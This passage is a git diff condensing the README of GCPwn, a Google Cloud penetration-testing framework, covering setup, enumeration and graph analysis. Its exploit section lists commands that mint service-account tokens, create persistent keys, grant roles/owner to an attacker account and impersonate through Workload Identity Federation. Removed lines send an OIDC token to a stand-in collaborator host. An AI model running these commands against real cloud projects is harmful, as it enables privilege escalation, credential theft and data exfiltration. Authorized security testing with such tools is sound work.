@@ -15,18 +15,13 @@
 - [Documentation](#documentation)
 - [Installation TLDR](#installation-tldr)
 - [First-Run TLDR](#first-run-tldr)
-- [Passthrough Mode TLDR](#passthrough-mode-tldr)
 - [Exploit Module TLDR](#exploit-module-tldr)
 - [OpenGraph TLDR](#opengraph-tldr)
 - [Module/Data Output TLDR](#moduledata-output-tldr)
 - [Audit / Logging TLDR](#audit--logging-tldr)
-- [Scripts Folder TLDR](#scripts-folder-tldr)
 - [Dependency Inventory](#dependency-inventory)
 - [Repository Layout](#repository-layout)
-- [Who Is This For?](#who-is-this-for)
-- [Author, Contributors, and License](#author-contributors-and-license)
-- [Resources](#resources)
-- [Credits](#credits)
+- [About](#about)
 
 ## Overview
 
@@ -36,71 +31,31 @@ GCPwn (G-C-pwn) is a Google Cloud offensive security assessment framework built 
 
 It is designed as a one-stop shop for three primary workflows:
 
-- **Reconnaissance and Enumeration:** Use success/fail API behavior trackedin the background, explicit `testIamPermissions` calls, and IAM binding analysis to understand effective permissions from clear-box (probably a config audit) to opaque scenarios (finding creds during a pentest). Export data in JSON/CSV/Excel formats, download artifacts as they are found (for example, Artifact Registry Python packages), and run broad discovery with `enum_all` and download data throughout with the `--download` flag.
+- **Reconnaissance and Enumeration:** Use success/fail API behavior tracked in the background, explicit `testIamPermissions` calls, and IAM binding analysis to understand effective permissions from clear-box (probably a config audit) to opaque scenarios (finding creds during a pentest). Export data in JSON/CSV/Excel formats, download artifacts as they are found (for example, Artifact Registry Python packages), and run broad discovery with `enum_all` and download data throughout with the `--download` flag.
 - **Exploitation:** Execute pre-packaged exploit workflows for blue-team validation and professional penetration-testing exercises.
 - **Graphing and OpenGraph:** Convert collected data into OpenGraph output for BloodHound-style analysis (see below). By default, graphing focuses on selected privilege-escalation edges and can be expanded with more verbose output, inheritance evaluation, and multi-permission edge logic.
 
-<p><strong><span style="color:red">Disclaimer:</span></strong> <span style="color:red">Use this tool only in systems, projects, and environments you own or are explicitly authorized to assess. Unauthorized use may violate law, policy, or terms of service.</span></p>
+> **Disclaimer:** Use this tool only in systems, projects, and environments you own or are explicitly authorized to assess. Unauthorized use may violate law, policy, or terms of service.
 
 
 ## Documentation
 
-Documentation is maintained in the GitHub Wiki:
-
-- https://github.com/NetSPI/gcpwn/wiki
-
-Quick wiki links:
-
-- Getting Started: https://github.com/NetSPI/gcpwn/wiki/Getting-Started
-- Authentication Reference: https://github.com/NetSPI/gcpwn/wiki/Authentication-Reference
-- Workspace Instructions: https://github.com/NetSPI/gcpwn/wiki/Workspace-Instructions
-- CLI Module Reference: https://github.com/NetSPI/gcpwn/wiki/CLI-Module-Reference
-- Common Use Cases: https://github.com/NetSPI/gcpwn/wiki/Common-Use-Cases
-- OpenGraph Overview and Usage: https://github.com/NetSPI/gcpwn/wiki/OpenGraph-Overview-and-Usage
-- OpenGraph Add Your Own Content: https://github.com/NetSPI/gcpwn/wiki/OpenGraph-Add-Your-Own-Content
-
-Additional project docs:
-
-- Contributing: `CONTRIBUTING.md`
-- Roadmap: `ROADMAP.md`
-- License: `LICENSE`
+Full documentation is in the [GitHub Wiki](https://github.com/NetSPI/gcpwn/wiki). Additional project docs: `CONTRIBUTING.md`, `ROADMAP.md`, `LICENSE`.
 
 ## Installation TLDR
 
-The installation strategy is to keep non-google dependencies minimal hopefully making it easier for you to get the tool approved if needed. `xlsxwriter` and `prettytable` are optional and can be installed only if you want those extra features, as shown below.
+Non-Google dependencies are kept minimal to ease enterprise install approval. `prettytable` and `xlsxwriter` are optional extras.
 
 ### Option 1: Local Git Clone Install
 
 ```bash
 git clone https://github.com/NetSPI/gcpwn.git
 cd gcpwn
-
-python3 -m venv .venv
-source .venv/bin/activate
+python3 -m venv .venv && source .venv/bin/activate
 pip install --upgrade pip
-```
-
-Base install (no optional table/excel dependencies):
-
-```bash
-pip install -r requirements.txt
-```
-
-Install optional table output support:
-
-```bash
-pip install prettytable==3.18.0
-```
-
-Install optional Excel export support:
-
-```bash
-pip install xlsxwriter==3.2.9
-```
-
-Run the tool:
-
-```bash
+pip install -r requirements.txt          # base install
+pip install prettytable==3.18.0          # optional: table output
+pip install xlsxwriter==3.2.9            # optional: Excel export
 python -m gcpwn
 ```
 
@@ -122,29 +77,12 @@ pip3 install "gcpwn[table,excel]"
 Run the tool:
 
 ```bash
-gcpwn
-```
-
-If your shell cannot find `gcpwn`, run:
-
-```bash
-python -m gcpwn
+gcpwn        # or: python -m gcpwn
 ```
 
 ### Option 3: Release Download
 
-Download a release binary from GitHub Releases:
-
-- https://github.com/NetSPI/gcpwn/releases
-
-Use the binary asset that aligns with your operating system and CPU architecture (for example, Linux/macOS/Windows and `amd64` vs `arm64`).
-
-Example (Linux/macOS):
-
-```bash
-chmod +x ./gcpwn
-./gcpwn
-```
+Download a release binary from GitHub Releases: https://github.com/NetSPI/gcpwn/releases
 
 ### Option 4: Docker
 
@@ -177,248 +115,105 @@ docker run --rm -it \
 
 ## First-Run TLDR
 
-1. Create/select a workspace by starting the program using one of the commands in the Installation section above.
-2. Load credentials (user/service/OAuth token). If you are using `gcloud`, you may need to run `gcloud config set project <PROJECT_ID>` when loading ADC-style credentials.
-3. Start with broad enumeration, ideally with **ONE of the options below**:
+1. Start the program (see Installation above), create/select a workspace, and load credentials (user/service/OAuth token). If you are using `gcloud` ADC, you may need to run `gcloud config set project <PROJECT_ID>` first.
+
+### GCP Enumeration
 
 ```bash
-# Minimal first pass: enumerate discovered GCP resources only (no testIamPermissions or download calls).
+# Minimal: enumerate resources only (no testIamPermissions or downloads)
 modules run enum_gcp
 
-# Common first pass: run testIamPermissions checks on supported resources.
-# Also runs a condensed list of permissions for org/folder/project resources.
+# Common: add --iam to run testIamPermissions on supported resources
 modules run enum_gcp --iam
 
-# ---- Speed options ----
-# --filter-enabled-services: probe each project's ENABLED APIs (serviceusage) ONCE, then
-# enumerate ONLY the services whose API is enabled instead of brute-forcing all ~40.
-# Falls back to running everything for a project if the probe is denied/empty.
-modules run enum_gcp --iam --filter-enabled-services
-
-# --parallel-services N: enumerate N services concurrently across projects (default 1 = sequential).
-modules run enum_gcp --iam --parallel-services 4
-
-# Both speed flags together:
+# Speed flags (can combine):
+# --filter-enabled-services: probe each project's enabled APIs first, skip disabled ones
+# --parallel-services N: enumerate N services concurrently (default 1 = sequential)
 modules run enum_gcp --iam --filter-enabled-services --parallel-services 4
 
-# ---- Download options ----
-# --download (no argument): download everything supported across all services
-# (bucket contents, secret values, function source, Cloud Run revision env, etc.)
+# Downloads:
+# --download: pull everything (buckets, secrets, function source, Cloud Run env, etc.)
+# --download <token>: pull one type only (buckets, secrets, metadata, cloudrun_revision_env, ...)
+# --dont-download <tokens>: pull everything except the listed types (comma-separated)
+# --download-timeout <seconds>: cap per-unit download time
 modules run enum_gcp --iam --download
-
-# --download <token>: download only a specific resource type.
-# Common tokens: metadata (lightweight only), buckets, secrets, cloudrun_revision_env
-# See Downloads-to-Disk wiki page for the full token list.
-modules run enum_gcp --iam --download metadata
 modules run enum_gcp --iam --download buckets
-modules run enum_gcp --iam --download cloudrun_revision_env
+modules run enum_gcp --iam --download --dont-download buckets,secrets --download-timeout 120
 
-# --dont-download <tokens>: download everything EXCEPT the listed types (comma-separated).
-modules run enum_gcp --iam --download --dont-download buckets
-modules run enum_gcp --iam --download --dont-download buckets,secrets
-
-# --download-timeout <seconds>: cap download time per unit to avoid getting stuck on large resources.
-# (per bucket for Cloud Storage; per download type per project elsewhere)
-modules run enum_gcp --iam --download --download-timeout 120
-
-# In-depth pass: --all-permissions includes large org/folder/project permission sets (10,000+ perms, executed in batches). Can take some time.
-# See: gcpwn/modules/gcp/resourcemanager/utilities/data/all_*_permissions.txt for the full list or to customize it.
-modules run enum_gcp --iam --all-permissions
-
-# In-depth pass + downloads
+# Full permission sweep: includes 10,000+ org/folder/project perms in batches (slow)
 modules run enum_gcp --iam --all-permissions --download
 
-# Pick specific services (comma/space separated tokens; omit to run all). See `-h` / --list-modules.
+# Target specific services only (comma/space separated; see -h / --list-modules)
 modules run enum_gcp --modules storage,iam gke
 
-# Reuse the already-cached project/folder/org hierarchy (skip Resource Manager re-discovery).
+# Skip re-enumerating the project/folder/org hierarchy if already cached
 modules run enum_gcp --iam --no-enum-resources
-
-# Google Workspace only (users/groups/admin-roles/OUs/domains/devices/OAuth grants).
-# Needs Workspace admin creds, OR a service account with domain-wide delegation ->
-# pass --impersonate <admin@domain> (or set it once: `configs set workspace_admin_subject <admin@domain>`):
-modules run enum_google_workspace --impersonate admin@yourdomain.com
-
-# Everything at once: enum_all = the GCP sweep + a once-only Google Workspace phase at the end:
-modules run enum_all --iam --parallel-services 3
-
-# Google Drive content download is opt-in (NOT covered by --download above). Add --download-google-drive
-# to ALSO pull Drive file content in the Workspace phase (runs enum_drive --all-users --download).
-# NOTE: beta / early version -- treat Drive download as experimental for now.
-modules run enum_all --iam --parallel-services 3 --download-google-drive
 ```
 
-4. Review what was collected:
+2. Review what was collected. Downloaded artifacts land under `gcpwn_output/` by default.
 
 ```bash
-# Downloaded artifacts are written under gcpwn_output/ by default.
-
-# Export collected data.
-# CSV/JSON work in base install; Excel requires the optional Excel dependency from the installation section.
+# Export all collected data (CSV/JSON base install; Excel requires optional xlsxwriter extra)
 data export csv
 data export json
 data export excel
 
-# Review current credential permissions discovered via testIamPermissions.
-# Use --csv to export full row-level permission data (to avoid truncation in terminal output).
+# Review permissions discovered via testIamPermissions (--csv avoids terminal truncation)
 creds info
 creds info --csv
 
-# Process enumerated IAM bindings and build IAM summaries.
+# Build IAM summaries
 modules run process_gcp_iam_bindings
 
-# Build BloodHound-compatible graph JSON.
-# Import output.json into BloodHound CE:
-# https://bloodhound.specterops.io/get-started/quickstart/community-edition-quickstart
+# Build BloodHound graph JSON (see OpenGraph TLDR below)
 modules run process_og_gcpwn_data --expand-inherited --reset --out output.json
-
-# Optional: push BloodHound custom node styling as a separate utility step.
-modules run process_og_node_color_images \
-  --push-custom-node-attributes-url http://127.0.0.1:8080/api/v2/custom-nodes \
-  --push-custom-node-attributes-token <BLOODHOUND_BEARER_TOKEN>
 ```
 
-## Passthrough Mode TLDR
+### Google Workspace Enumeration
 
-Passthrough mode runs a **single module from the shell** without dropping into the interactive workspace REPL — handy for CI, scripting, or one-off runs. There are two flavors:
-
-- **Unauthenticated** — run a `unauth_*` module with **no credentials at all**. This implicitly uses a workspace called `PASSTHROUGH`.
-- **Authenticated (drive-through)** — run any module against a **stored credential** by naming the workspace and credential. That credential must already have been added to the workspace in a prior interactive session.
-
-Examples:
+Enumerates users, groups, admin roles, OUs, domains, devices, and OAuth grants. Requires Workspace admin credentials, or a service account with domain-wide delegation — pass `--impersonate admin@yourdomain.com` (or set it once with `configs set workspace_admin_subject`).
 
 ```bash
-# --- Unauthenticated (no creds needed; unauth_* modules only) ---
-# Via the installed console script:
-gcpwn --module unauth_apikey_enum_all_scopes --api-key AIza...
-# Same thing via the python module entrypoint:
-python -m gcpwn --module unauth_bucketbrute --keyword acme --check
+# Workspace only
+modules run enum_google_workspace --impersonate admin@yourdomain.com
 
-# --- Authenticated drive-through (runs against a stored credential) ---
-# Enumerate IAM against the credential's own project:
-gcpwn --module enum_iam --workspace WORKSPACE_NAME --cred CRED_NAME --current-project
-# Target a specific project (or a comma-separated list):
-gcpwn --module enum_iam --workspace WORKSPACE_NAME --cred CRED_NAME --project-id my-project
-# Fan out across every project already known to the workspace, 3 services at a time:
-gcpwn --module enum_gcp --workspace WORKSPACE_NAME --cred CRED_NAME --all-projects --parallel-services 3
+# GCP + Workspace in one pass
+modules run enum_all --iam --parallel-services 3
+
+# Also pull Google Drive file content (beta — treat as experimental)
+modules run enum_all --iam --parallel-services 3 --download-google-drive
 ```
-
-Everything after the recognized flags is passed straight to the module, so `-h` and module-specific flags work in passthrough too. `--workspace`/`--cred` are what switch it from the unauthenticated path to the authenticated drive-through.
-
-As in the first-run examples, `--parallel-services N` (accepted by `enum_all`/`enum_gcp`) enumerates GCP services concurrently across projects — **default is `1` = sequential**; set it higher to fan out. In drive-through it's resumable: if a run is interrupted, re-run the exact same command and completed `(project, service)` units are skipped.
 
 ## Exploit Module TLDR
 
-GCPwn ships a set of exploit modules organized into five categories. All modules share the same passthrough invocation pattern — `--module <name>` plus any module-specific flags. Pass `-h` to any module for the full flag list, or see the [Exploit Module Reference](https://github.com/NetSPI/gcpwn/wiki/Exploit-Module-Reference) wiki page for deep-dive examples, flag tables, and native `gcloud` equivalents.
-
-### Single-Permission Movement
-
-These exploits require only **one key permission** to reach a target SA identity or elevate access. No `iam.serviceAccounts.actAs` needed.
+GCPwn ships exploit modules covering single-permission token theft, multi-permission SA impersonation, and IAM manipulation. All use the same invocation pattern — `--module <name>` from the shell, or `modules run <name>` in the REPL. Pass `-h` to any module for the full flag list.
 
 ```bash
-# Mint a short-lived OAuth2 access token for a target SA
-# (requires iam.serviceAccounts.getAccessToken on the target)
+# Single-permission: mint a short-lived OAuth2 token for a target SA
+# (requires iam.serviceAccounts.getAccessToken)
 modules run exploit_generate_access_token \
-  --target-sa projects/PROJECT_ID/serviceAccounts/TARGET_SA_EMAIL
-
-# Sign a JWT as the target SA and exchange it for a full OAuth2 access token
-# (requires iam.serviceAccounts.signJwt or signBlob on the target)
-modules run exploit_sign_jwt_as_sa \
   --target-sa TARGET_SA_EMAIL
 
-# Create a long-lived SA JSON key (no expiry — persists indefinitely)
-# (requires iam.serviceAccountKeys.create on the target)
-modules run exploit_service_account_keys \
-  --create \
-  --target-sa projects/PROJECT_ID/serviceAccounts/TARGET_SA_EMAIL \
-  --assume
-
-# Grant any IAM role on any supported resource type
+# Single-permission: grant any IAM role on any supported resource
 # (requires <resource>.setIamPolicy)
 modules run exploit_gcp_setiampolicy \
-  --service project \
-  --project-id PROJECT_ID \
-  --member user:attacker@example.com \
-  --role roles/owner
-```
+  --service project --project-id PROJECT_ID \
+  --member user:attacker@example.com --role roles/owner
 
-### Multi-Permission Movement
-
-These paths require two or more permissions. Two sub-patterns depending on what you get back:
-
-#### Calling APIs as the Target SA
-
-The service makes API calls authenticated as the target SA — you control what is called but never receive the token itself. Side-effect mutations only (IAM grants, key operations, etc.).
-
-```bash
-# Create a Cloud Scheduler job that calls setIamPolicy as a privileged SA
-# (requires cloudscheduler.jobs.create + iam.serviceAccounts.actAs on TARGET_SA)
+# Multi-permission: create a Cloud Scheduler job that runs as a privileged SA
+# (requires cloudscheduler.jobs.create + iam.serviceAccounts.actAs)
 modules run exploit_cloudscheduler_job \
-  --target-sa TARGET_SA_EMAIL \
-  --action make-admin \
-  --cleanup
+  --target-sa TARGET_SA_EMAIL --action make-admin --cleanup
 
-# Create a Cloud Tasks HTTP task authenticated as a target SA
-# (requires cloudtasks.tasks.create + iam.serviceAccounts.actAs on TARGET_SA)
-modules run exploit_cloudtasks_task_as_sa \
-  --target-sa TARGET_SA_EMAIL \
-  --action make-admin \
-  --cleanup
-```
-
-#### Getting an OAuth2 Token Directly
-
-Set up Workload Identity Federation to exchange any trusted external identity token for a full OAuth2 access token for the target SA. The token comes back to you — no side-effect-only limitation.
-
-```bash
-# Setup: create WIF pool + provider + IAM binding on the target SA
+# Multi-permission: set up WIF to exchange an external OIDC token for a full OAuth2 token
 # (requires iam.workloadIdentityPools.create + workloadIdentityPoolProviders.create
-#  + iam.serviceAccounts.setIamPolicy on TARGET_SA)
+#  + iam.serviceAccounts.setIamPolicy)
 modules run exploit_wif_impersonation \
-  --mode setup \
-  --target-sa TARGET_SA_EMAIL \
-  --provider-type google \
-  --restrict-to-caller
-
-# Exchange: swap an external OIDC token for TARGET_SA's OAuth2 access token
-# (no extra permissions needed — works against any existing WIF pool/provider)
-modules run exploit_wif_impersonation \
-  --mode exchange \
-  --target-sa TARGET_SA_EMAIL \
-  --pool-id POOL_ID \
-  --provider-id PROVIDER_ID \
-  --external-token OIDC_TOKEN \
-  --save-as-cred TARGET_SA_CRED
+  --mode setup --target-sa TARGET_SA_EMAIL \
+  --provider-type google --restrict-to-caller
 ```
 
-### OIDC Access
-
-These paths deliver a **Google-signed OIDC identity token** for the target SA — not an OAuth2 access token. Use for Cloud Run/IAP authentication, WIF exchange, or proving SA identity to third-party APIs.
-
-```bash
-# Mint an OIDC identity token directly for a target SA
-# (requires iam.serviceAccounts.getOpenIdToken on the target)
-modules run exploit_get_oidc_token \
-  --target-sa TARGET_SA_EMAIL \
-  --audience https://TARGET_CLOUD_RUN_URL
-
-# Create an API Gateway with TARGET_SA as the service account;
-# ESPv2 delivers a Google-signed OIDC JWT to your callback URL on every request
-# (requires apigateway.apiconfigs.create + apigateway.gateways.create/update
-#  + iam.serviceAccounts.actAs on TARGET_SA)
-modules run exploit_apigateway_as_sa_oidc \
-  --target-sa TARGET_SA_EMAIL \
-  --exfil-url https://BURP_COLLABORATOR_HOST/apigw \
-  --cleanup
-
-# Once you have the OIDC JWT, parse it and optionally exchange via WIF:
-modules run exploit_apigateway_as_sa_oidc \
-  --oidc-token eyJhbGciOiJSUzI1NiJ9... \
-  --wif-provider projects/PROJECT_NUMBER/locations/global/workloadIdentityPools/POOL_ID/providers/PROVIDER_ID \
-  --save-as-cred wif-access-token
-```
-
-See the [Exploit Module Reference](https://github.com/NetSPI/gcpwn/wiki/Exploit-Module-Reference) for the full flag reference, native `gcloud` equivalents, example scenarios, and the complete table of released and coming-soon modules.
+See the [Exploit Module Reference](https://github.com/NetSPI/gcpwn/wiki/Exploit-Module-Reference) for the complete module list, all flag options, and native `gcloud` equivalents.
 
 ---
 
@@ -430,13 +225,6 @@ modules run process_og_gcpwn_data --expand-inherited --reset --out Bloodhound_Ou
 ```
 
 ### Graphing Strategy
-
-OpenGraph module structure note:
-
-- User-callable OpenGraph entry modules live under `gcpwn/modules/opengraph/enumeration/`.
-- OpenGraph processing implementations live under `gcpwn/modules/opengraph/processing/`.
-- `process_og_gcpwn_data` is the primary graph generation/export module.
-- `process_og_node_color_images` is the dedicated utility module for pushing custom node color/icon metadata to BloodHound.
 
 You might notice edges go to `role@location` instead of going directly to the project. This preserves authorization fidelity in the graph. If User A has `compute.admin` on Project A and User B has `storage.admin` on Project A, drawing both users directly to Project A and then Project A to all resources would incorrectly imply both users can reach the same resources when User A can only get to compute and User B can only get to storage. The correct model is to route each user through their specific role binding node at that location, and only then fan out to resources that role can actually affect.
 
@@ -459,195 +247,50 @@ User B --> storage_admin@project:A --> Storage Resources in Project A
 Generate OpenGraph JSON:
 
 ```bash
-modules run process_og_gcpwn_data --out opengraph_output.json --reset [--include-all] [--expand-inherited] [--cond-eval]
-
-# Example
-(<staging-project-2>:ABC)> modules run process_og_gcpwn_data --expand-inherited --reset --out my_output.json
-[*] Step 1: users_groups (Users/Groups graph)
-[*] Completed users_groups: +92 nodes, +0 edges
-[*] Step 2: iam_bindings (IAM bindings graph)
-[*] Completed iam_bindings: +109 nodes, +201 edges
-[*] Step 3: inferred_permissions (Inferred permissions graph)
-[*] Completed inferred_permissions: +2 nodes, +2 edges
-[*] Step 4: resource_expansion (Resource expansion graph)
-[*] Completed resource_expansion: +63 nodes, +62 edges
-[*] Pruned isolated service-account IAM-binding islands (pairs=17, key_islands=5, nodes=50, edges=28).
-[*] Pruned orphan implied-IAM-binding nodes (implied_bindings=2, nodes=2, edges=2).
-[*] Pruned isolated service-account nodes (service_accounts=43, nodes=43, edges=0).
+# General-purpose command for most use cases — see optional flags below for granular control
+# output.json then feeds into text-based pathfinding or BloodHound depending on your use case
+modules run process_og_gcpwn_data --expand-inherited --reset --out output.json
+[*] Step 1: users_groups      +92 nodes, +0 edges
+[*] Step 2: iam_bindings      +109 nodes, +201 edges
+[*] Step 3: inferred_perms    +2 nodes, +2 edges
+[*] Step 4: resource_expansion +63 nodes, +62 edges
 [*] OpenGraph generation complete. Nodes: 171 | Edges: 235
-[*] Saved graph JSON to my_output.json
-
-
-# Pass the output JSON into your local installation of BloodHound
-> head TEST.json -n 20
-{
-  "metadata": {
-    "source_kind": "GCPBase"
-  },
-  "graph": {
-    "nodes": [
-      {
-        "id": "allUsers",
-        "kinds": [
-          "GCPAllUsers",
-          "GCPPrincipal"
-        ],
-        "properties": {
-          "display_name": "allUsers",
-          "source": "iam_members"
-        }
-      },
-      {
-        "id": "combo_iambinding:RESET_COMPUTE_STARTUP_SA@project:<Project_ID>#06e0003fe1",
-        "kinds": [
-      [TRUNCATED]
-
+[*] Saved graph JSON to output.json
 ```
 
-For node color/icon customization in BloodHound, see [OpenGraph Node Customize TLDR](#opengraph-node-customize-tldr) below.
+Then import `output.json` into [BloodHound CE](https://bloodhound.specterops.io/get-started/quickstart/community-edition-quickstart).
 
 Optional flags:
 
 - `--include-all`: include broader relationship output that might not be a direct privilege-escalation path (for example, a binding that exists but is not a direct avenue to escalate privileges).
 - `--expand-inherited`: expand inherited IAM scope relationships.
-- `--cond-eval`: currently preserves conditional workflow plumbing (placeholder behavior).
 - `--reset`: clear prior OpenGraph DB state before generation.
+- `--add-context [TOKEN[,TOKEN...]]`: by default all context checks are off — edges fire whenever the IAM binding exists, without requiring that related resource metadata or service agent data was actually collected. Use `--add-context` to opt in to stricter filtering when you ran a full enum and want fewer false positives. Bare `--add-context` enables everything (same as `all`). Tokens can be combined with commas.
 
-Then import the JSON into [BloodHound CE](https://bloodhound.specterops.io/get-started/quickstart/community-edition-quickstart).
+  | Token | Example |
+  |---|---|
+  | `resource-metadata` | Cloud Functions V1 deployment: to deploy a function and run code as the target SA, you also need `actAs` on the Cloud Build SA that actually performs the build — that's a **second SA** you must control, not the target. Without this token the edge fires if you have `actAs` on any SA + the function permissions. With it, gcpwn additionally checks that there's a Cloud Build SA in the project that actually has the minimum build permissions (`is_cf_build_capable`). Use this when you want to know whether the full chain is feasible, not just whether the IAM binding is there. |
+  | `target-perms` | Dataflow job: the job needs to call `dataflow.jobs.get` on itself to initialise. Without this token the edge fires on the IAM binding alone. With it, gcpwn checks that the target SA actually holds that permission (confirmed via enumeration), so you only see paths where the job would actually run. |
+  | `service-agent` | Vertex AI job: GCP automatically grants its own service agent `serviceAccountTokenCreator` on SAs so it can run jobs as them. Without this token the edge assumes that grant is in place. With it, gcpwn requires the service agent binding was actually found during IAM enumeration. Only use this if your enum was thorough enough to capture service-agent bindings. |
+  | `all` | All three checks above |
 
-### Adding Your Own Edges TLDR
+  ```bash
+  # Default — no context checks, maximum edge coverage (may include false positives)
+  modules run process_og_gcpwn_data --expand-inherited --reset --out output.json
 
-If you want to add your own privilege-escalation edge (or any edge) to be called out by default, edit `og_defined_edges.json` and add your rule. You need to know which permissions you want to flag. We cover adding a single-permission edge below, and the wiki covers multi-permission edge rules.
+  # You ran a full enum with --iam; enable all checks for the most accurate graph
+  modules run process_og_gcpwn_data --expand-inherited --reset --out output.json \
+    --add-context all
+  # (same as bare --add-context)
+  modules run process_og_gcpwn_data --expand-inherited --reset --out output.json \
+    --add-context
 
-#### Add a Single-Permission Edge
+  # Only enforce resource-metadata checks (you have deep enum but no service-agent data)
+  modules run process_og_gcpwn_data --expand-inherited --reset --out output.json \
+    --add-context resource-metadata,target-perms
+  ```
 
-Let's assume we want to call out `cloudkms.cryptoKeys.update` and add it to our default single-permission rules.
-
-1. Add to the permission --> role dictionary
-   - If your target permission (i.e. `cloudkms.cryptoKeys.update`) is not already included, add the permission on a newline to `scripts/build_predfined_perm_to_role_input.txt`
-   - With your own GCP creds (for example, a free GCP account) in your own private GCP environment, run `./scripts/build_predefined_perm_to_roles.sh scripts/build_predfined_perm_to_role_input.txt > perm_to_role_mappings.json` as an authenticated user. This script gets all permissions for all predefined roles in a GCP environment to show which roles map to your target permission. You can also add the mapping manually to `gcpwn/mappings/og_permission_to_roles_map.json` using https://docs.cloud.google.com/iam/docs/roles-permissions
-   - You should see the permission --> role(s) mapping in `perm_to_role_mappings.json`. Replace `gcpwn/mappings/og_permission_to_roles_map.json` with content of `perm_to_role_mappings.json`
-2. Add a rule definition to `og_defined_edges.json` (Note multi-permission rules are covered in the wiki). In our case, it might look like the entry below. Note `resource_scopes_possible` is where one might see a binding with those permissions, and `resource_types` are the actual resource nodes you will be drawing edges to. For example, you might see `cloudkms.cryptoKeys.update` attached to a project IAM binding or attached directly to a key IAM binding, but the final node in either case will be a key node and NOT a project per the reasoning stated above. If `cloudkms.cryptoKeys.update` is attached to a project IAm binding, gcpwn will fan out edges to key nodes discovered in that project rather than end at a project node.
-
-```json
-"single_permission_rules": {
-  "CAN_DISABLE_KMS_KEY": {
-    "permission": "cloudkms.cryptoKeys.update",
-    "description": "Can update KMS crypto key settings including disabling or changing key behavior.",
-    "resource_scopes_possible": ["project", "kmscryptokey"],
-    "target_selector": {
-      "mode": "resource_types",
-      "resource_types": ["kmscryptokey"]
-    }
-  }
-}
-```
-
-3. A final OpenGraph edge might then look like the following when ingested in BloodHound
-
-```text
-user:alice@example.com
-  -[HAS_IAM_BINDING]->
-iambinding:roles/cloudkms.admin@project:my-project
-  -[CAN_DISABLE_KMS_KEY]->
-resource:projects/my-project/locations/us-central1/keyRings/prod/cryptoKeys/app-key
-```
-
-### OpenGraph Node Customize TLDR
-
-Use this after importing graph JSON into BloodHound if you want the OpenGraph node colors/icons.
-
-Direct flags:
-
-```bash
-modules run process_og_node_color_images \
-  --push-custom-node-attributes-url http://127.0.0.1:8080/api/v2/custom-nodes \
-  --custom-node-auth-mode signature \
-  --push-custom-node-attributes-token-id <TOKEN_ID> \
-  --push-custom-node-attributes-token-key <TOKEN_KEY>
-```
-
-Interactive:
-
-```text
-(None:None)> modules run process_og_node_color_images
-[*] No arguments supplied. Launching BloodHound custom-node sync setup.
-[*] BloodHound custom-node URL (press Enter to use default: http://127.0.0.1:8080/api/v2/custom-nodes):
-> Custom-node sync: choose auth mode
->> [1] Bearer JWT
->> [2] API key signature
-> [3] Exit
-> Choose an option: 2
-> Choose a saved BloodHound API token or enter a new one:
->> [1] Saved Token ID: <TOKEN_ID> (http://127.0.0.1:8080/api/v2/custom-nodes)
->> [2] Enter a new API token ID/key
-> [3] Exit
-> Choose an option: 1
-[*] custom-nodes sync complete: unchanged=46, updated=0, created=0
-```
-
-### OpenGraph Cypher TLDR
-
-These examples assume your OpenGraph JSON has already been imported into Neo4j/BloodHound-compatible tooling. Remove/alter `LIMIT` line as needed.
-
-1. See all nodes and edges
-
-```cypher
-MATCH (n)-[r]->(m)
-RETURN n, r, m
-LIMIT 1000
-```
-
-2. See all nodes and edges minus service-agent-associated data
-
-```cypher
-MATCH (n)-[r]->(m)
-WHERE coalesce(n.is_service_agent, false) = false
-  AND coalesce(m.is_service_agent, false) = false
-  AND coalesce(n.service_agent_role, false) = false
-  AND coalesce(m.service_agent_role, false) = false
-RETURN n, r, m
-LIMIT 1000
-```
-
-3. See all nodes and edges where IAM edges are inferred only
-
-```cypher
-MATCH (p)-[:HAS_IMPLIED_PERMISSIONS]->(g)-[r]->(t)
-WHERE type(r) STARTS WITH "INFERRED_"
-RETURN p, g, r, t
-LIMIT 1000
-```
-
-4. See all nodes and edges where IAM edges are binding-based only
-
-```cypher
-MATCH (p)-[seed:HAS_IAM_BINDING|HAS_COMBO_BINDING]->(g)
-OPTIONAL MATCH (g)-[r]->(t)
-WHERE r IS NULL OR NOT type(r) STARTS WITH "INFERRED_"
-RETURN p, seed, g, r, t
-LIMIT 1000
-```
-
-5. Find paths to `roles/owner` or any custom role (replace `ABC_Name`)
-
-```cypher
-MATCH p=(principal)-[:HAS_IAM_BINDING]->(binding:GCPIamSimpleBinding)
-WHERE binding.role_name IN ["roles/owner", "ABC_Name"]
-OPTIONAL MATCH (binding)-[r]->(target)
-RETURN principal, binding, r, target, p
-LIMIT 1000
-```
-
-6. Identify paths where a service account leads to another service account
-
-```cypher
-MATCH p=(sa1:GCPServiceAccount)-[*1..6]->(sa2)
-WHERE (sa2:GCPServiceAccount OR sa2:GCPServiceAccountResource)
-  AND sa1 <> sa2
-RETURN p
-LIMIT 500
-```
+  See [OpenGraph Context Checks](https://github.com/NetSPI/gcpwn/wiki/OpenGraph-Context-Checks) in the wiki for the full list of edges that use each check.
 
 ### Text-Based Attack Path Analysis TLDR
 
@@ -689,7 +332,7 @@ Use `--expanded` to show every raw graph node and edge instead, including IAM bi
         └─[HAS_IAM_BINDING]─> roles/owner@org:123456789  (holds roles/owner on organizations/123456789)
 ```
 
-Other target selectors:
+Other target selectors and filters:
 
 ```bash
 # find paths to a specific service account
@@ -701,38 +344,85 @@ modules run process_og_attack_paths --graph-json output.json --to-role roles/own
 # show every privilege reachable from a specific principal (all roles + SAs)
 modules run process_og_attack_paths --graph-json output.json --from serviceAccount:attacker@my-project.iam.gserviceaccount.com --to-any --all-paths --summary
 
+# scope to a specific project; skip principals that already hold the target directly
+modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --at-scope projects/my-project --no-direct
+
+# skip Google-managed service agents as path sources (cuts expected-by-design noise)
+modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --exclude-service-agents
+
 # machine-readable JSON output
 modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --json --output paths.json
 ```
 
-Scope and filter a query (common workflows):
+### OpenGraph Node Customize TLDR
+
+Run this after importing graph JSON into BloodHound to push custom node colors/icons. Run it with no arguments to get an interactive setup wizard.
 
 ```bash
-# everyone who can reach owner ON a specific project -- also surfaces principals who can
-# GRANT it via setIamPolicy (roles/owner, projectIamAdmin, organizationAdmin, custom roles)
-modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --at-scope projects/my-project
-
-# owner EXACTLY on the org itself, not grants inherited down into its folders/projects
-modules run process_og_attack_paths --graph-json output.json --to-role roles/owner --at-scope organizations/123456789 --exact-scope
-
-# only privilege-escalation paths -- drop principals that already hold the target directly
